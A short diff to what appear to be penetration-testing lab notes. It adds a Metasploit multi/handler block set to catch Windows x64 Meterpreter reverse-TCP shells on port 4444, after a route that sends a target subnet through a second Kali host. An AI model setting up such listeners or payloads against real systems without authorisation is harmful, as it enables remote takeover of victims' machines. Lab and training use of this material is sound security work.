@@ -384,3 +384,11 @@ On kali1 route the target subnet via kali2
 # Send 10.10.10.0/24 through Kali 2
 sudo ip route add 10.10.10.0/24 via 192.168.1.20
 ```
+
+```bash
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 0.0.0.0
+set LPORT 4444
+run -j
+```
